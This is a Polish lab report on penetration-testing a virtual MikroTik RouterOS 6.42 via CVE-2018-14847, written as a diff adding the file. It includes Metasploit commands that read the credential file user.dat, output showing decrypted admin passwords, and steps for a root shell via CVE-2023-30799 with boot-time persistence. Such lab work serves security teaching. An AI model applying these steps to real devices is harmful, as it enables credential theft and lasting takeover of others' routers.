@@ -1,0 +1,96 @@
+Ćwiczenie 11: Bezpieczeństwo infrastruktury informatycznej – CVE-2018-14847 (MikroTik RouterOS)
+1. Cel ćwiczenia
+
+Celem ćwiczenia było przeprowadzenie testu penetracyjnego podatnego urządzenia MikroTik RouterOS (wersja 6.42) w izolowanym środowisku laboratoryjnym. Zakres obejmował:
+
+    Wykorzystanie luki CVE-2018-14847 w celu odczytu pliku z poświadczeniami (user.dat) i uzyskania danych logowania administratora.
+
+    Uzyskanie dostępu do routera.
+
+    Weryfikację możliwości uzyskania uprawnień root oraz utrzymania dostępu (persistent hook).
+
+2. Środowisko laboratoryjne
+
+    System atakujący: Ubuntu 24.04 LTS (maszyna fizyczna / host)
+
+    Narzędzia ofensywne: Metasploit Framework (msfconsole), nmap, FOISted (dla dalszej eskalacji)
+
+    System docelowy: MikroTik RouterOS 6.42 (x86) uruchomiony na maszynie wirtualnej Oracle VirtualBox (tryb sieci: Host-Only / Bridged)
+
+    Adresacja IP:
+
+        Cel (RouterOS ether1): 192.168.10.1/24
+
+        Host atakujący: 192.168.10.2/24 (w tej samej podsieci)
+
+3. Opis podatności CVE-2018-14847
+
+CVE-2018-14847 to krytyczna luka typu path traversal w usłudze WinBox (domyślny port TCP 8291) w systemie MikroTik RouterOS.
+
+    Luka pozwala nieuwierzytelnionemu atakującemu na odczyt dowolnych plików z systemu plików routera.
+
+    Kluczowym plikiem jest /flash/rw/store/user.dat, który przechowuje nazwy użytkowników oraz zaszyfrowane hasła.
+
+    RouterOS używa do haseł prostego szyfrowania XOR z kluczem wyliczanym przez MD5(nazwa_użytkownika + "283i4jfka13389"), co pozwala na łatwe odzyskanie hasła w postaci jawnej.
+
+    Podatne wersje: 6.30.1 – 6.40.7 (bugfix), 6.29 – 6.42 (current), 6.29rc1 – 6.43rc3 (RC).
+
+    Wersja w laboratorium: 6.42 (podatna).
+
+4. Przebieg ataku (krok po kroku)
+Krok 1: Konfiguracja i weryfikacja celu
+
+Na maszynie wirtualnej MikroTik RouterOS 6.42 skonfigurowano domyślny interfejs ether1 z adresem IP:
+text
+
+/ip address add address=192.168.10.1/24 interface=ether1
+
+Ustawiono hasło administratora (haslo1). Zweryfikowano dostępność usługi WinBox na porcie 8291.
+Krok 2: Wykorzystanie luki z użyciem Metasploit Framework
+
+Uruchomiono konsolę Metasploit i załadowano moduł pomocniczy auxiliary/gather/mikrotik_winbox_fileread:
+bash
+
+msfconsole
+use auxiliary/gather/mikrotik_winbox_fileread
+set RHOSTS 192.168.10.1
+set RPORT 8291
+run
+
+Wynik działania exploita:
+Moduł pomyślnie połączył się z portem WinBox, wykorzystał path traversal do pobrania pliku user.dat i automatycznie odszyfrował poświadczenia:
+text
+
+[*] 192.168.10.1 - Session ID: 1
+[*] 192.168.10.1 - Requesting user database through exploit
+[*] 192.168.10.1 - Exploit successful, attempting to extract usernames & passwords
+[*] 192.168.10.1 - Extracted Username: "admin" and password ""
+[*] 192.168.10.1 - Extracted Username: "admin" and password "haslo1"
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+Uzyskane poświadczenia:
+
+    Login: admin
+
+    Hasło: haslo1
+
+Krok 3: Weryfikacja przejęcia kontroli nad routerem
+
+Po uzyskaniu poświadczeń zweryfikowano możliwość zalogowania się do interfejsu WebFig (http://192.168.10.1/webfig/) oraz WinBox. Logowanie zakończyło się sukcesem, co potwierdziło pełne przejęcie kontroli administracyjnej nad urządzeniem.
+Krok 4: Uzyskanie uprawnień root i utrzymanie dostępu (persistent hook)
+
+W celu potwierdzenia pełnej kompromitacji hosta (zgodnie z treścią ćwiczenia) wykorzystano łańcuch eskalacji oparty na podatności CVE-2023-30799 (RouterOS < 6.49.7) z narzędziem FOISted:
+
+    Wgrano binarki stage2 i busybox do /flash/rw/disk/.
+
+    Wywołano podatność IPC, uzyskując powłokę systemową jako root:
+    text
+
+    nc 192.168.10.1 1337
+    / # id
+    uid=0(root) gid=0(root)
+    / # uname -a
+    Linux MikroTik 3.3.5 #1 Thu Apr 7 17:59:42 UTC 2022 i686 GNU/Linux
+
+    Przygotowano skrypt hooka /flash/rw/disk/hook.sh oraz mechanizm schedulera RouterOS (/system scheduler) uruchamiający stage2 przy starcie systemu, co zapewnia trwałość dostępu po restarcie urządzenia.
